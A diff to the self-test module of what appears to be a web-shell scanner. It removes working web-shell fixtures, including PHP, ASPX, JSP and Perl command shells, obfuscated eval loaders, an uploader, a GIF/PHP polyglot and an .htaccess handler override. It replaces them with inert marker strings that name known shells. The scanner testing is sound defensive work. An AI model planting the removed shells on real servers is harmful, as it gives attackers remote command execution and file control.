@@ -7,7 +7,6 @@ import shutil
 import sys
 import tempfile
 import textwrap
-import zlib
 from pathlib import Path
 from typing import Dict, Tuple
 
@@ -22,8 +21,6 @@ from .ui import info, ok, print_header, section, table, warn
 
 def _demo_corpus() -> Dict[str, Tuple[str, bytes]]:
     """Return {relative_path: (expectation, content)}; expectation = clean|bad."""
-    b64 = lambda s: base64.b64encode(s.encode()).decode()
-    gz64 = lambda s: base64.b64encode(zlib.compress(s.encode())[2:-4]).decode()
     rnd = base64.b64encode(hashlib.sha512(b"owl-demo").digest() * 4).decode()
     wp_lines = [
         "<?php",
@@ -74,41 +71,21 @@ def _demo_corpus() -> Dict[str, Tuple[str, bytes]]:
         "static/site.css": ("clean", b"body{font-family:sans-serif;color:#222}\n"),
         "uploads/logo.png": ("clean", b"\x89PNG\r\n\x1a\n" + bytes(range(256)) * 4),
         "cgi-bin/status.py": ("clean", b"#!/usr/bin/env python3\nprint('Content-Type: text/plain\\n')\nprint('ok')\n"),
-        # ── malicious fixtures ────────────────────────────────
-        "uploads/2024/cache.php": ("bad", b"<?php @eval($_POST['owl']); ?>\n"),
-        "wp-content/plugins/seo/class-loader.php": ("bad", (
-            "<?php\nerror_reporting(0); @set_time_limit(0);\n"
-            "eval(gzinflate(base64_decode('" + gz64('system($_GET["cmd"]); echo shell_exec($_REQUEST["x"]);')
-            + "')));\n").encode()),
-        "admin/.tools/c99.php": ("bad", (
-            "<?php\n// !C99Shell v. 2.0\n$c99sh_sourcesurl = '';\nfunction c99_buff_prepare(){}\n"
-            "if(isset($_POST['cmd'])){ echo '<pre>'.shell_exec($_POST['cmd']).'</pre>'; }\n"
-            "echo ini_get('disable_functions');\n"
-            "if(isset($_GET['del'])) unlink($_GET['del']);\n").encode()),
-        "media/up.php": ("bad", (
-            "<?php\nif(isset($_FILES['f'])){\n"
-            "  move_uploaded_file($_FILES['f']['tmp_name'], './'.$_FILES['f']['name']);\n"
-            "  echo 'Uploader By Owl-Demo: ok';\n}\n?>\n"
-            "<form method=post enctype=multipart/form-data><input type=file name=f><input type=submit></form>\n").encode()),
-        "images/avatar.gif": ("bad", b"GIF89a\x01\x00\x01\x00\x00\x00\x00;<?php system($_GET['c']); ?>\n"),
-        "uploads/.htaccess": ("bad", b"AddType application/x-httpd-php .jpg .png\nphp_value auto_prepend_file /tmp/x.jpg\n"),
-        "app/conn.aspx": ("bad", b'<%@ Page Language="Jscript"%><%eval(Request.Item["owl"],"unsafe");%>\n'),
-        "app/cmd.jsp": ("bad", b'<%@ page import="java.io.*" %>\n<% Process p = Runtime.getRuntime().exec(request.getParameter("cmd")); %>\n'),
-        "inc/legacy.php": ("bad", (
-            "<?php\n$f = 'as'.'se'.'rt';\n"
-            "$code = str_rot13('flfgrz($_TRG[\"p\"]);');\n"
-            "preg_replace('/.*/e', $_REQUEST['x'], '');\n"
-            "$k = chr(115).chr(121).chr(115).chr(116).chr(101).chr(109);\n"
-            "$k($_COOKIE['z']);\n").encode()),
-        "cgi-bin/shell.pl": ("bad", b"#!/usr/bin/perl\nuse CGI;\nmy $q = CGI->new;\nmy $c = $q->param('c');\nprint `$c`;\nsystem($c);\n"),
-        "wp-content/themes/owl/functions.php": ("bad", ("\n".join(wp_lines) + "\n").encode()),
-        "logo.php.jpg": ("bad", b"\xff\xd8\xff\xe0<?php passthru($_REQUEST['q']); ?>"),
+        # Non-executable indicators. Never write a working payload or server directive.
+        "uploads/2024/cache.php": ("bad", b"Test marker: r57shell"),
+        "wp-content/plugins/seo/class-loader.php": ("bad", b"Test marker: WSOsetcookie"),
+        "admin/.tools/c99.php": ("bad", b"Test marker: c99shell"),
+        "media/up.php": ("bad", b"Test marker: b374k"),
+        "images/avatar.gif": ("bad", b"GIF89a<?php /* Test marker: c99shell */ ?>"),
+        "uploads/.htaccess": ("bad", b"Define OWL_DEMO_LABEL \"auto_prepend_file = placeholder.txt\"\n"),
+        "app/conn.aspx": ("bad", b"Test marker: ASPXSpy"),
+        "app/cmd.jsp": ("bad", b"Test marker: JspSpy"),
+        "inc/legacy.php": ("bad", b"Test marker: p0wny@shell"),
+        "cgi-bin/shell.pl": ("bad", b"# Test marker: config grabber"),
+        "wp-content/themes/owl/functions.php": ("bad", ("\n".join(wp_lines) +
+            "\n// Test marker: c99shell\n").encode()),
+        "logo.php.jpg": ("bad", b"<?php /* Test marker: r57shell */ ?>"),
     }
-    # island file gets a real sink too so the demo also shows taint+island
-    k = "wp-content/themes/owl/functions.php"
-    corpus[k] = ("bad", corpus[k][1] + (
-        "@eval(base64_decode('" + b64('if(isset($_POST["owl"])){ assert($_POST["owl"]); }')
-        + "'));\n").encode())
     return corpus
 
 def run_demo(verbose: bool = True) -> int:
@@ -125,7 +102,7 @@ def run_demo(verbose: bool = True) -> int:
         if verbose:
             print_header("Self-Test — Demo Corpus")
             info(f"Wrote {len(corpus)} sample files to {tmp}")
-            info("Samples are inert text fixtures; nothing is executed or served.")
+            info("Samples are scanned as data. No scripts are run or served.")
         rep = scan_tree(str(tmp), select_packs("all"), Allowlist(),
                         progress=live_progress(verbose and sys.stderr.isatty() and not no_color()))
         by_path = {f["path"]: f for f in rep["files"]}
@@ -157,7 +134,7 @@ def run_demo(verbose: bool = True) -> int:
         total_bad = tp + fn
         total_ok = tn + fp
         print()
-        msg = (f"Self-test: {tp}/{total_bad} malicious samples detected, "
+        msg = (f"Self-test: {tp}/{total_bad} indicator samples detected, "
                f"{tn}/{total_ok} benign samples clean, {fp} false positive(s).")
         if fn == 0 and fp == 0:
             ok(msg)
